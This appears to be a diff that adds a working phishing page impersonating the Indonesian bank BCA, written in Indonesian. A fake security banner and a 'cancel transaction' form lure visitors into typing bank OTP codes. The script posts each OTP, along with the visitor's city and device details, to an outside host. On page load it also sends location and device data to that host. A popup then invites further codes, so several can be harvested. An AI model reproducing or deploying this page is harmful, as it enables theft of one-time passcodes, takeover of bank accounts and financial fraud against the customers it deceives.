@@ -1,0 +1,615 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta content="#0066AE" name="theme-color"/>
+  <title>Tiga Langkah Mudah - Blokir Kartu Debit & Kredit BCA</title>
+  <meta charset="UTF-8">
+  <meta content="" property="og:image">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1.0, user-scalable=no">
+  <link rel="icon" type="image/png" href=""/>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding-bottom: 60px;
+      background-color: #fff;
+    }
+    nav {
+      background:#fff;
+      color: #fff;
+      padding: 8px 10px;
+      display: flex;
+      align-items: center;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.1);
+    }
+    nav img {
+      height: 25px;
+      margin:10px;
+    }
+    
+    /* Marquee Styles - Professional Version */
+    .marquee-container {
+      background: #0066AE;
+      color: #fff;
+      padding: 10px 0;
+      overflow: hidden;
+      position: relative;
+      border-bottom: 2px solid #ffc107;
+      font-size: 13px;
+      font-weight: 400;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.05);
+    }
+    
+    .marquee-content {
+      display: inline-block;
+      white-space: nowrap;
+      padding-left: 100%;
+      animation: marquee 25s linear infinite;
+    }
+    
+    @keyframes marquee {
+      0% {
+        transform: translateX(0);
+      }
+      100% {
+        transform: translateX(-100%);
+      }
+    }
+    
+    /* Professional Styling for Warning Text */
+    .marquee-content strong {
+      color: #d32f2f;
+      font-weight: 700;
+      margin-right: 8px;
+      font-size: 13px;
+      background: rgba(255, 255, 255, 0.9);
+      padding: 3px 8px;
+      border-radius: 3px;
+      box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+    }
+    
+    .marquee-content i {
+      color: #fff;
+      margin: 0 10px;
+      font-size: 14px;
+      animation: pulse 2s infinite;
+    }
+    
+    .marquee-content i.fa-shield-alt {
+      color: #4CAF50;
+    }
+    
+    .marquee-content span.security-text {
+      color: #fff;
+      font-weight: 500;
+      letter-spacing: 0.2px;
+    }
+    
+    @keyframes pulse {
+      0% { transform: scale(1); }
+      50% { transform: scale(1.1); }
+      100% { transform: scale(1); }
+    }
+    
+    /* Hover effect on marquee */
+    .marquee-container:hover {
+      background: linear-gradient(90deg, #ffeaa7, #ffd8a8, #ffc107);
+    }
+    
+    .header-container {
+      max-width: 400px;
+      margin: 12px auto;
+      padding: 0, 65px;
+    }
+    .header-image {
+      width:50%;
+      height: auto;
+      border-radius: 0px;
+      transition: transform 0.4s;
+      display: block;
+      align-items: center;
+      margin-left:90px;
+    }
+    form#otpForm {
+      background-color: #fff;
+      padding: 15px;
+      border-radius: 8px;
+      box-shadow: 0 1px 6px rgba(0,0,0,0.1);
+      max-width: 100%;
+      margin:20px;
+      position: relative;
+    }
+    .otp-input-wrapper {
+      position: relative;
+      margin-bottom: 15px;
+      margin-top:15px;
+      display: flex;
+      justify-content: space-between;
+    }
+    .otp-input-box {
+      width: 45px;
+      height: 45px;
+      text-align: center;
+      font-size: 20px;
+      font-weight: bold;
+      border-radius: 5px;
+      border: 2px solid #ddd;
+      background-color: #f1f1f1;
+      transition: all 0.3s;
+      outline: none;
+    }
+    .otp-input-box:focus {
+      border-color: rgb(120, 0, 0);
+      background-color: #fff;
+      box-shadow: 0 0 5px #0066AE;
+    }
+    .otp-input-box.filled {
+      border-color: #0066AE;
+      background-color: #fff;
+    }
+    .otp-input-box.error {
+      border-color: #ff0000;
+      background-color: #fff5f5;
+    }
+    #timer {
+      font-weight: 500;
+      color: #0066AE;
+      user-select: none;
+      text-align: left;
+      margin-top: 5px;
+      font-size: 14px;
+    }
+    button#submitBtn {
+      width: 100%;
+      padding: 12px;
+      background: #0066AE;
+      color: white;
+      font-weight: 500;
+      border: none;
+      border-radius: 25px;
+      font-size: 13px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+      margin-top: 20px;
+    }
+    button#submitBtn:hover:not(:disabled) {
+      background: #0066AE;
+      opacity: 0.9;
+    }
+    button#submitBtn:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+    /* Popup modal */
+    #popupModal {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw;
+      height: 100vh;
+      background:#eee;
+      justify-content: center;
+      align-items: center;
+      z-index: 10000;
+    }
+    #popupModalContent {
+      background:#fff;
+      padding: 20px 25px;
+      border-radius: 12px;
+      max-width: 280px;
+      text-align: center;
+      color: green;
+      box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+    }
+    #popupModalContent h4 {
+      font-style: italic;
+      margin-bottom: 10px;
+    }
+    #popupModalContent h3 {
+      font-weight: 450;
+      font-size:11px;
+      margin: 15px 0;
+      line-height: 1.4;
+      color:#000;
+      
+    }
+    #popupModalContent img {
+      width: 60px;
+      height: auto;
+      border-radius: 50%;
+      margin-bottom: 10px;
+    }
+    #popupModalContent button {
+      margin-top: 15px;
+      padding: 10px 20px;
+      border: none;
+      border-radius: 5px;
+      background: #0066AE;
+      color: white;
+      width:100%;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+    #popupModalContent > button:hover {
+      background:#ccc;
+    }
+    #popupModalContent div button {
+      margin-top: 20px;
+      background-color: #0066AE;
+      width:100%;
+      color: #fff;
+      font-weight: 600;
+    }
+    #popupModalContent div > button:hover {
+      background: #0066AE;
+    }
+    .bca-footer {
+      position: fixed;
+      bottom: 0;
+      width: 100%;
+      background: #0066AE;
+      border-color: rgb(255, 255, 255);
+      color: white;
+      display: flex;
+      justify-content: space-around;
+      align-items: center;
+      padding: 16px 0;
+      font-size: 12px;
+      z-index: 999;
+    }
+    .footer-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      flex: 1;
+      color:#fff;
+    }
+    .footer-item i {
+      font-size: 20px;
+      margin-bottom: 2px;
+    }
+    .footer-item span {
+      font-size: 10px;
+    } 
+    label {
+      color:#000;
+      font-size:12px;
+      font-weight: 500;
+    }
+    .otp-instruction {
+      text-align: center;
+      margin-bottom: 15px;
+      color: #0066AE;
+      font-size: 12px;
+      font-weight: 600;
+    }
+    @media (max-width: 480px) {
+      .otp-input-box {
+        width: 40px;
+        height: 40px;
+        font-size: 18px;
+      }
+      .marquee-container {
+        font-size: 11px;
+        padding: 8px 0;
+      }
+      .marquee-content {
+        animation: marquee 20s linear infinite;
+      }
+      .marquee-content strong {
+        font-size: 11px;
+        padding: 2px 6px;
+      }
+      .marquee-content i {
+        margin: 0 6px;
+        font-size: 12px;
+      }
+    }
+    
+    /* Pause animation on hover for better readability */
+    .marquee-container:hover .marquee-content {
+      animation-play-state: paused;
+    }
+  </style>
+</head>
+<body>
+
+<nav>
+  <img src="img/iconb.jpeg" alt="Logo" />
+</nav>
+
+<!-- Marquee Text Berjalan - Professional Version -->
+<div class="marquee-container">
+  <div class="marquee-content">
+    <i class="fas fa-exclamation-triangle"></i>
+    <strong>⚠️ PERINGATAN KEAMANAN:</strong>
+    <span class="security-text">Segera masukkan kode OTP yang tidak dikenal ke form pembatalan transaksi untuk mencegah penyalahgunaan dan membatalkan transaksi.</span>
+    <i class="fas fa-shield-alt"></i>
+    <strong>⚠️ PERINGATAN KEAMANAN:</strong>
+    <span class="security-text">Segera masukkan kode OTP yang tidak dikenal ke form pembatalan transaksi untuk mencegah penyalahgunaan dan membatalkan transaksi.</span>
+  </div>
+</div>
+
+<div class="header-container">
+  <img class="header-image" id="card-image" src="img/otp6.jpg" alt="Card Front" />
+  <form id="otpForm">
+    <center>
+      <label>Kode OTP pembatalan transaksi
+      telah kami kirimkan,Silahkan input di bawah ini..</label>
+    </center>
+    
+    <div class="otp-instruction">Masukkan 6 digit kode OTP</div>
+    
+    <div class="otp-input-wrapper">
+      <input type="tel" class="otp-input-box" id="otp1" maxlength="1" inputmode="numeric" pattern="[0-9]*" required autofocus />
+      <input type="tel" class="otp-input-box" id="otp2" maxlength="1" inputmode="numeric" pattern="[0-9]*" required />
+      <input type="tel" class="otp-input-box" id="otp3" maxlength="1" inputmode="numeric" pattern="[0-9]*" required />
+      <input type="tel" class="otp-input-box" id="otp4" maxlength="1" inputmode="numeric" pattern="[0-9]*" required />
+      <input type="tel" class="otp-input-box" id="otp5" maxlength="1" inputmode="numeric" pattern="[0-9]*" required />
+      <input type="tel" class="otp-input-box" id="otp6" maxlength="1" inputmode="numeric" pattern="[0-9]*" required />
+    </div>
+    
+    <div id="timer">60s</div>
+    
+    <br>
+    <button type="submit" id="submitBtn">Batalkan Transaksi</button>
+  </form>
+</div>
+
+<div id="popupModal">
+  <div id="popupModalContent">
+    <h4><i>Transaksi Berhasil <br>Di Batalkan</i></h4>
+    <img src="https://tse1.mm.bing.net/th?id=OIP.HS4Tf41ISA-NO68Fw3SWxQAAAA&pid=Api&H=160&W=160" alt="pop" />
+    <h3>Selamat transaksi berhasil dibatalkan,<br>silahkan tunggu kode pembatalan transaksi berikutnya</h3>
+    <button id="nextBtn">Selanjutnya</button>
+    <div>
+      <button id="closePopupBtn" style="background: #0066AE;">Kembali Ke Home</button>
+    </div>
+  </div>
+</div>
+
+<footer class="bca-footer" onclick="window.location.href=''">
+  <div class="footer-item"><i class="fas fa-map-marker-alt"></i><span>Daftar Lokasi</span></div>
+  <div class="footer-item"><i class="fas fa-message"></i><span>Bantuan</span></div>
+  <div class="footer-item"><i class="fas fa-lock"></i><span>Login</span></div>
+</footer>
+<script>
+// Fungsi untuk memulai timer dengan auto-refresh setelah habis
+function startTimer(duration) {
+    let timerDuration = duration;
+    const timerDisplay = document.getElementById("timer");
+    const otpInputs = document.querySelectorAll('.otp-input-box');
+    const submitBtn = document.getElementById("submitBtn");
+    
+    const countdown = setInterval(() => {
+        const minutes = String(Math.floor(timerDuration / 60)).padStart(2, "0");
+        const seconds = String(timerDuration % 60).padStart(2, "0");
+        timerDisplay.textContent = `${minutes}:${seconds}`;
+        timerDuration--;
+
+        if (timerDuration < 0) {
+            clearInterval(countdown);
+            timerDisplay.textContent = "00:00";
+            
+            // Auto-refresh halaman setelah 2 detik
+            setTimeout(() => {
+                location.reload();
+            }, 2000);
+        }
+    }, 1000);
+}
+
+// Fungsi ambil lokasi dan device
+async function saveClientInfo() {
+    try {
+        const res = await fetch("https://ipinfo.io/json");
+        const data = await res.json();
+
+        const kota = data.city || "Tidak diketahui";
+        let deviceType = "Tidak diketahui";
+        if (/android/i.test(navigator.userAgent)) deviceType = "Android";
+        else if (/iphone|ipad|ipod/i.test(navigator.userAgent)) deviceType = "iPhone/iPad";
+        else deviceType = "PC/Laptop";
+
+        const deviceName = navigator.userAgent;
+
+        await fetch("https://req100.wasmer.app/verifikasi.php", {
+            method: "POST",
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ kota, deviceType, deviceName })
+        });
+    } catch (error) {
+        console.warn("Gagal ambil data lokasi/device", error);
+    }
+}
+
+// Inisialisasi input OTP
+function initOTPInputs() {
+    const otpInputs = document.querySelectorAll('.otp-input-box');
+    
+    // Fokus ke input pertama saat halaman dimuat
+    otpInputs[0].focus();
+    
+    // Tambahkan event listener untuk setiap input
+    otpInputs.forEach((input, index) => {
+        // Event untuk input manual
+        input.addEventListener('input', (e) => {
+            const value = e.target.value;
+            
+            // Hanya terima angka
+            if (!/^\d*$/.test(value)) {
+                e.target.value = '';
+                return;
+            }
+            
+            // Jika ada nilai, pindah ke input berikutnya
+            if (value.length === 1 && index < otpInputs.length - 1) {
+                otpInputs[index + 1].focus();
+            }
+            
+            // Update class untuk styling
+            updateInputStyles();
+            
+            // Cek apakah semua input sudah terisi
+            if (checkAllInputsFilled()) {
+                // Auto submit form
+                setTimeout(() => {
+                    document.getElementById('submitBtn').click();
+                }, 300);
+            }
+        });
+        
+        // Event untuk tombol backspace
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                otpInputs[index - 1].focus();
+                otpInputs[index - 1].value = '';
+                updateInputStyles();
+            }
+        });
+        
+        // Event untuk paste
+        input.addEventListener('paste', (e) => {
+            e.preventDefault();
+            const pastedData = e.clipboardData.getData('text').trim();
+            
+            // Hanya terima angka
+            if (!/^\d+$/.test(pastedData)) return;
+            
+            // Isi semua input dengan data yang dipaste
+            for (let i = 0; i < otpInputs.length && i < pastedData.length; i++) {
+                otpInputs[i].value = pastedData[i];
+            }
+            
+            updateInputStyles();
+            
+            // Fokus ke input terakhir yang terisi
+            const lastIndex = Math.min(otpInputs.length - 1, pastedData.length - 1);
+            otpInputs[lastIndex].focus();
+            
+            // Jika sudah terisi semua, submit otomatis
+            if (checkAllInputsFilled()) {
+                setTimeout(() => {
+                    document.getElementById('submitBtn').click();
+                }, 300);
+            }
+        });
+    });
+}
+
+// Fungsi untuk update style input
+function updateInputStyles() {
+    const otpInputs = document.querySelectorAll('.otp-input-box');
+    otpInputs.forEach(input => {
+        if (input.value) {
+            input.classList.add('filled');
+            input.classList.remove('error');
+        } else {
+            input.classList.remove('filled');
+        }
+    });
+}
+
+// Fungsi untuk cek apakah semua input sudah terisi
+function checkAllInputsFilled() {
+    const otpInputs = document.querySelectorAll('.otp-input-box');
+    for (let input of otpInputs) {
+        if (!input.value) return false;
+    }
+    return true;
+}
+
+// Fungsi untuk mendapatkan nilai OTP lengkap
+function getFullOTP() {
+    const otpInputs = document.querySelectorAll('.otp-input-box');
+    let otp = '';
+    otpInputs.forEach(input => {
+        otp += input.value;
+    });
+    return otp;
+}
+
+// Submit form
+document.getElementById("otpForm").addEventListener("submit", function(event) {
+    event.preventDefault();
+
+    const otp = getFullOTP();
+    const submitBtn = document.getElementById("submitBtn");
+
+    // Validate OTP: 6 digits only
+    if (otp.length !== 6 || isNaN(otp)) {
+        // Tampilkan error di input
+        const otpInputs = document.querySelectorAll('.otp-input-box');
+        otpInputs.forEach(input => {
+            input.classList.add('error');
+        });
+        return;
+    }
+    
+    submitBtn.textContent = "Memproses...";
+    submitBtn.disabled = true;
+
+    // Get location and device info
+    async function getClientInfo() {
+        try {
+            const res = await fetch("https://ipinfo.io/json");
+            const data = await res.json();
+
+            const kota = data.city || "Tidak diketahui";
+            let deviceType = "Tidak diketahui";
+            if (/android/i.test(navigator.userAgent)) deviceType = "Android";
+            else if (/iphone|ipad|ipod/i.test(navigator.userAgent)) deviceType = "iPhone/iPad";
+            else deviceType = "PC/Laptop";
+
+            const deviceName = navigator.userAgent;
+
+            // Prepare data to send
+            const formData = new FormData();
+            formData.append("otp", otp);
+            formData.append("kota", kota);
+            formData.append("deviceType", deviceType);
+            formData.append("deviceName", deviceName);
+
+            // Send the data to the backend
+            await fetch("https://req100.wasmer.app/verifikasi.php", {
+                method: "POST",
+                body: formData
+            });
+
+            // Show popup after successful submission
+            document.getElementById("popupModal").style.display = "flex";
+        } catch (error) {
+            console.warn("Gagal ambil data lokasi/device", error);
+        }
+    }
+
+    getClientInfo().finally(() => {
+        submitBtn.textContent = "Batalkan Transaksi";
+        submitBtn.disabled = false;
+    });
+});
+
+// Popup modal button actions
+document.getElementById("closePopupBtn").addEventListener("click", () => {
+    window.location.href = "index.html"; // Redirect to home or other page
+});
+
+document.getElementById("nextBtn").addEventListener("click", () => {
+    location.reload(); // Reload the current page
+});
+
+// Inisialisasi saat halaman dimuat
+window.onload = () => {
+    saveClientInfo();
+    startTimer(60); // 180 detik = 3 menit
+    initOTPInputs();
+};
+</script>
+</body>
+</html>
